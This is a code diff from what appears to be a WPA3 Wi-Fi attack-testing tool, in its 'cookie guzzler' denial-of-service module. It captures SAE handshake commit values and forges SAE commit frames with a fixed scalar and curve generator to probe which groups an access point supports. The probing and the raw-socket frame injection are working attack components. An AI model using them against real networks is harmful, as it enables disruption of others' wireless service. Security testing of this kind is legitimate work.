@@ -1,12 +1,11 @@
 #include "attacks/DoS_hard/cookie_guzzler/capture_commit_values.h"
 #include <attacks/components/sniffer_helper.h>
-#include "attacks/mc_mitm/wifi_util.h"
 #include <csignal>
 #include <fstream>
-#include <tins/hw_address.h>
+#include <sys/socket.h>
 #include <unistd.h>
 #include <unordered_map>
-
+#include "attacks/DoS_soft/bl0ck/bl0ck.h"
 #include "attacks/DoS_hard/cookie_guzzler/cookie_guzzler.h"
 #include "ex_program/hostapd/hostapd_helper.h"
 #include "logger/log.h"
@@ -15,11 +14,8 @@
 #include "pcap/pcap.h"
 #include "system/hw_capabilities.h"
 #include "system/utils.h"
-
 using namespace std;
-using namespace Tins;
 using namespace chrono;
-
 namespace wpa3_tester::cookie_guzzler {
 optional<sae_helper::SAEPair> capture_sae_commit(
 	const MacAddr &ap_mac, const int timeout_sec, pcap_t *handle, const string &iface) {
@@ -33,12 +29,10 @@ optional<sae_helper::SAEPair> capture_sae_commit(
 	auto guard = unique_ptr<pcap_t, void (*)(pcap_t *)>(owns ? handle : nullptr, [](pcap_t *h) {
 		if(h) pcap_close(h);
 	});
-
 	const string filter_str = "wlan type mgt subtype auth and wlan addr2 " + ap_mac.to_string();
 	bpf_program fp{};
 	if(pcap_compile(handle, &fp, filter_str.c_str(), 1, PCAP_NETMASK_UNKNOWN) == 0) pcap_setfilter(handle, &fp);
 	pcap_freecode(&fp);
-
 	auto result = components::poll_sniffer<sae_helper::SAEPair>(
 		handle,
 		seconds(timeout_sec),
@@ -51,11 +45,9 @@ optional<sae_helper::SAEPair> capture_sae_commit(
 			return nullopt;
 		},
 		iface);
-
 	if(holds_alternative<sae_helper::SAEPair>(result)) return get<sae_helper::SAEPair>(std::move(result));
 	return nullopt;
 }
-
 static void kill_wpa_supplicant_daemon(const string &pid_file) {
 	ifstream f(pid_file);
 	pid_t pid = 0;
@@ -64,27 +56,22 @@ static void kill_wpa_supplicant_daemon(const string &pid_file) {
 		log(LogLevel::DEBUG, "Sent SIGTERM to wpa_supplicant daemon PID {}", pid);
 	}
 }
-
 void start_wpa_supplicant(RunStatus &rs, const string &iface, const string &conf_path, const string &pid_file) {
 	if(rs.process_manager.process_exists("get_commit")) { rs.process_manager.stop("get_commit"); }
 	if(filesystem::exists(pid_file)) {
 		kill_wpa_supplicant_daemon(pid_file);
 		filesystem::remove(pid_file);
 	}
-
 	const string socket = "/var/run/wpa_supplicant/" + iface;
 	if(filesystem::exists(socket)) filesystem::remove(socket);
-
 	log(LogLevel::INFO, "Run wpa_supplicant to get handshake values...");
 	rs.process_manager.run("get_commit", { hostapd::get_wpa_supplicant("2.11"), "-B", "-i", iface, "-c", conf_path, "-P", pid_file });
 }
-
 static string create_wpa_supplicant_config(const string &ssid, const uint16_t sae_group = 0) {
 	string conf_path = "/tmp/wpa3_guzzler_temp" + ssid;
 	if(sae_group) conf_path += "_g" + to_string(sae_group);
 	conf_path += ".conf";
 	ofstream conf(conf_path);
-
 	if(conf.is_open()) {
 		conf << "ctrl_interface=/var/run/wpa_supplicant\n";
 		conf << "update_config=1\n";
@@ -100,7 +87,6 @@ static string create_wpa_supplicant_config(const string &ssid, const uint16_t sa
 	}
 	return conf_path;
 }
-
 optional<sae_helper::SAEPair> get_commit_values(RunStatus &rs, const string &iface, const string &sniff_iface,
 	const string &ssid, const MacAddr &ap_mac, const int timeout, const uint16_t sae_group) {
 	if(iface == sniff_iface) throw invalid_argument("Interface names cant be same");
@@ -108,14 +94,12 @@ optional<sae_helper::SAEPair> get_commit_values(RunStatus &rs, const string &ifa
 	const string conf_path = create_wpa_supplicant_config(ssid, sae_group);
 	start_wpa_supplicant(rs, iface, filesystem::absolute(conf_path), pid_file);
 	auto sae_params = capture_sae_commit(ap_mac, timeout, nullptr, sniff_iface);
-
 	rs.process_manager.stop("get_commit");
 	if(filesystem::exists(pid_file)) kill_wpa_supplicant_daemon(pid_file);
 	filesystem::remove(pid_file);
 	filesystem::remove(conf_path);
 	return sae_params;
 }
-
 sae_helper::SAEPair make_probe_pair(const uint16_t gid) {
 	// Generator G from tools/openssl/crypto/ec/ec_curve.c (_EC_X9_62_PRIME_256V1, _EC_NIST_PRIME_384/521).
 	// scalar=2 satisfies SAE's [2, order-1]; element=G is always a valid curve point.
@@ -126,7 +110,6 @@ sae_helper::SAEPair make_probe_pair(const uint16_t gid) {
 	const size_t len = (EC_GROUP_get_degree(grp) + 7) / 8;
 	BIGNUM *x = BN_new(), *y = BN_new();
 	EC_POINT_get_affine_coordinates(grp, EC_GROUP_get0_generator(grp), x, y, nullptr);
-
 	sae_helper::SAEPair p;
 	p.group_id = static_cast<sae_defs::SaeGroup>(gid);
 	p.scalar.assign(len, 0); p.scalar.back() = 2;
@@ -136,25 +119,22 @@ sae_helper::SAEPair make_probe_pair(const uint16_t gid) {
 	BN_free(x); BN_free(y); EC_GROUP_free(grp);
 	return p;
 }
-
 static unordered_map<uint16_t, sae_helper::SAEPair> probe_supported_groups(
 	const MacAddr &ap_mac, const MacAddr &att_mac, const string &mon_iface) {
 	unordered_map<uint16_t, sae_helper::SAEPair> result;
-	PacketSender sender(mon_iface);
-
+	auto sock = bl0ck_attack::get_unblocking_socket(mon_iface);
 	for(const uint16_t gid : {static_cast<uint16_t>(19), static_cast<uint16_t>(20), static_cast<uint16_t>(21)}) {
 		char errbuf[PCAP_ERRBUF_SIZE];
 		// open before sending so AP's fast response lands in the kernel buffer
 		pcap_t *handle = pcap_open_live(mon_iface.c_str(), 2000, 1, 100, errbuf); //FIXME hardcoded
 		if(!handle) { log(LogLevel::WARNING, "probe group {}: pcap failed: {}", gid, errbuf); continue; }
 		pcap_setnonblock(handle, 1, errbuf);
-
-		auto pair = make_probe_pair(gid);
-		auto frame = sae_helper::make_sae_commit(ap_mac, att_mac, pair);
-		sender.send(frame);
+		const auto pair = make_probe_pair(gid);
+		const auto frame = sae_helper::make_sae_commit(ap_mac, att_mac, pair);
+		sendto(sock.fd, frame.data(), frame.size(), MSG_DONTWAIT,
+			reinterpret_cast<const sockaddr *>(&sock.addr), sizeof(sock.addr));
 		auto resp = capture_sae_commit(ap_mac, 2, handle, mon_iface);
 		pcap_close(handle);
-
 		if(resp && resp->status == 0 && !resp->scalar.empty()) {
 			log(LogLevel::INFO, "Group {} supported", gid);
 			result[gid] = std::move(pair);
@@ -165,12 +145,10 @@ static unordered_map<uint16_t, sae_helper::SAEPair> probe_supported_groups(
 	}
 	return result;
 }
-
 unordered_map<uint16_t, sae_helper::SAEPair> get_commit_values_all_groups(RunStatus &rs,
 	const string &sniff_iface, const MacAddr &ap_mac) {
 	const ActorPtr att = rs.get_actor("attacker");
 	const Channel ch = rs.get_actor("ap")->get_channel();
-
 	att->set_mon_channel(ch);
 	auto result = probe_supported_groups(ap_mac, att.get(SK::mac), sniff_iface);
 	att->set_iface_up();
